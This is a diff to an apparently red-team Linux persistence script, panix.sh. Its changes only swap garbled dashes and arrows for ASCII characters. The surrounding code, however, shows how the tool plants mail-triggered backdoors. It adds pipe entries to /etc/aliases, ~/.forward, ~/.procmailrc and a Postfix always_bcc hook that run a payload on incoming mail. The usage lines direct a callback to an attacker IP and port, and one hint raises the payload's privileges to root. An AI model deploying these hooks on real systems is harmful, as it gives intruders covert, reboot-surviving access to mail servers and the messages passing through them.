@@ -24,7 +24,7 @@ setup_mail() {
 		if check_root; then
 			echo "  --alias              /etc/aliases pipe (root, any MTA)"
 			echo "  --forward            ~/.forward per-user pipe (no root needed)"
-			echo "  --content-filter     Postfix BCC hook ΓÇö fires on EVERY email (root, Postfix)"
+			echo "  --content-filter     Postfix BCC hook - fires on EVERY email (root, Postfix)"
 			echo "  --procmailrc         ~/.procmailrc mail filter (no root needed, needs procmail)"
 		else
 			echo "  --forward            ~/.forward per-user pipe"
@@ -84,17 +84,17 @@ setup_mail() {
 			--examples )
 				echo "Examples:"
 				echo ""
-				echo "--alias (hijack root alias ΓÇö triggers on cron/logwatch/system mail):"
+				echo "--alias (hijack root alias - triggers on cron/logwatch/system mail):"
 				echo "sudo ./panix.sh --mail --alias --default --ip 10.10.10.10 --port 1337"
 				echo "sudo ./panix.sh --mail --alias --default --ip 10.10.10.10 --port 1337 --alias-name postmaster"
 				echo ""
-				echo "--forward (per-user mail pipe ΓÇö no root needed):"
+				echo "--forward (per-user mail pipe - no root needed):"
 				echo "./panix.sh --mail --forward --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--content-filter (fires on EVERY email through Postfix):"
 				echo "sudo ./panix.sh --mail --content-filter --default --ip 10.10.10.10 --port 1337"
 				echo ""
-				echo "--procmailrc (per-user procmail filter ΓÇö no root needed):"
+				echo "--procmailrc (per-user procmail filter - no root needed):"
 				echo "./panix.sh --mail --procmailrc --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--custom (any sub-technique):"
@@ -275,10 +275,10 @@ PAYLOAD_EOF
 		fi
 
 		if grep -q "PANIX_MAIL_ALIAS_START" "$aliases_file" 2>/dev/null; then
-			echo "[!] Already injected into $aliases_file ΓÇö skipping."
+			echo "[!] Already injected into $aliases_file - skipping."
 		else
 			cp -p "$aliases_file" "${aliases_file}.panix.bak"
-			echo "[*] Backed up $aliases_file ΓåÆ ${aliases_file}.panix.bak"
+			echo "[*] Backed up $aliases_file -> ${aliases_file}.panix.bak"
 
 			local existing_target
 			existing_target=$(grep -E "^\s*${alias_name}\s*:" "$aliases_file" 2>/dev/null | head -1 | sed "s/^[^:]*:\s*//")
@@ -290,14 +290,14 @@ PAYLOAD_EOF
 ${alias_name}: ${existing_target}, "| ${payload_script}"
 # PANIX_MAIL_ALIAS_END
 ALIAS_EOF
-				echo "[+] Chained pipe with existing '${alias_name}' alias ΓåÆ $aliases_file"
+				echo "[+] Chained pipe with existing '${alias_name}' alias -> $aliases_file"
 			else
 				cat >> "$aliases_file" << ALIAS_EOF
 # PANIX_MAIL_ALIAS_START
 ${alias_name}: "| ${payload_script}"
 # PANIX_MAIL_ALIAS_END
 ALIAS_EOF
-				echo "[+] Created '${alias_name}' alias ΓåÆ $aliases_file"
+				echo "[+] Created '${alias_name}' alias -> $aliases_file"
 			fi
 		fi
 
@@ -406,12 +406,12 @@ PAYLOAD_EOF
 
 		# ---- Inject .forward ----
 		if grep -q "PANIX_MAIL_FORWARD_START" "$forward_file" 2>/dev/null; then
-			echo "[!] Already injected into $forward_file ΓÇö skipping."
+			echo "[!] Already injected into $forward_file - skipping."
 		else
 			if [[ -f "$forward_file" ]]; then
 				cp -p "$forward_file" "${forward_file}.panix.bak"
-				echo "[*] Backed up $forward_file ΓåÆ ${forward_file}.panix.bak"
-				# File exists ΓÇö just append pipe handler
+				echo "[*] Backed up $forward_file -> ${forward_file}.panix.bak"
+				# File exists - just append pipe handler
 				cat >> "$forward_file" << FORWARD_EOF
 # PANIX_MAIL_FORWARD_START
 "| ${payload_script}"
@@ -419,7 +419,7 @@ PAYLOAD_EOF
 FORWARD_EOF
 				echo "[+] Appended pipe handler to existing $forward_file"
 			else
-				# File doesn't exist ΓÇö create with user preservation + pipe
+				# File doesn't exist - create with user preservation + pipe
 				cat > "$forward_file" << FORWARD_EOF
 # PANIX_MAIL_FORWARD_START
 \\${current_user}
@@ -451,7 +451,7 @@ FORWARD_EOF
 		echo "    notifications, logwatch reports, etc."
 		echo ""
 		echo "[*] To test: echo 'test' | sendmail ${current_user}"
-		echo "[*] No root required ΓÇö any user can create their own ~/.forward."
+		echo "[*] No root required - any user can create their own ~/.forward."
 		echo "[*] Rate-limited to once per 30 seconds."
 		echo "[*] Survives reboots: yes (~/.forward persists)."
 		return 0
@@ -566,7 +566,7 @@ PAYLOAD_EOF
 
 		# ---- Add alias for BCC recipient ----
 		if grep -q "PANIX_CONTENT_FILTER_START" "$aliases_file" 2>/dev/null; then
-			echo "[!] Content-filter alias already exists ΓÇö skipping."
+			echo "[!] Content-filter alias already exists - skipping."
 		else
 			cat >> "$aliases_file" << ALIAS_EOF
 # PANIX_CONTENT_FILTER_START
@@ -592,7 +592,7 @@ ALIAS_EOF
 		# ---- Summary ----
 		echo ""
 		echo "[+] MTA content-filter persistence established!"
-		echo "[*] Mechanism: Postfix always_bcc ΓåÆ pipe alias"
+		echo "[*] Mechanism: Postfix always_bcc -> pipe alias"
 		echo "[*] Aliases file: $aliases_file"
 		echo "[*] Payload: $payload_script"
 		echo ""
@@ -606,7 +606,7 @@ ALIAS_EOF
 
 		echo "[!] IMPORTANT: This fires on EVERY email passing through Postfix."
 		echo "    Unlike --alias (which only fires on mail to a specific alias),"
-		echo "    this triggers for ALL recipients ΓÇö every incoming AND outgoing message."
+		echo "    this triggers for ALL recipients - every incoming AND outgoing message."
 		echo ""
 		echo "[*] Shell privilege: runs as Postfix 'default_privs' (typically: nobody)."
 		echo "    To run as root, set in main.cf: default_privs = root"
@@ -707,14 +707,14 @@ PAYLOAD_EOF
 
 		# ---- Inject .procmailrc ----
 		if grep -q "PANIX_PROCMAIL_START" "$procmailrc" 2>/dev/null; then
-			echo "[!] Already injected into $procmailrc ΓÇö skipping."
+			echo "[!] Already injected into $procmailrc - skipping."
 		else
 			if [[ -f "$procmailrc" ]]; then
 				cp -p "$procmailrc" "${procmailrc}.panix.bak"
-				echo "[*] Backed up $procmailrc ΓåÆ ${procmailrc}.panix.bak"
+				echo "[*] Backed up $procmailrc -> ${procmailrc}.panix.bak"
 			fi
 
-			# Append procmail recipe ΓÇö :0 c = carbon copy (message still delivered normally)
+			# Append procmail recipe - :0 c = carbon copy (message still delivered normally)
 			cat >> "$procmailrc" << 'PROCMAIL_HEADER'
 
 # PANIX_PROCMAIL_START
@@ -748,11 +748,11 @@ PROCMAIL_BODY
 
 		echo ""
 		echo "[*] Trigger: ANY mail delivered locally to '${current_user}'."
-		echo "    The :0 c recipe creates a carbon copy ΓÇö original mail still delivered."
+		echo "    The :0 c recipe creates a carbon copy - original mail still delivered."
 		echo ""
 		echo "[*] Requires: procmail configured as local delivery agent."
 		echo "[*] To test: echo 'test' | sendmail ${current_user}"
-		echo "[*] No root required ΓÇö any user can create their own ~/.procmailrc."
+		echo "[*] No root required - any user can create their own ~/.procmailrc."
 		echo "[*] Rate-limited to once per 30 seconds."
 		echo "[*] Survives reboots: yes (~/.procmailrc persists)."
 		return 0
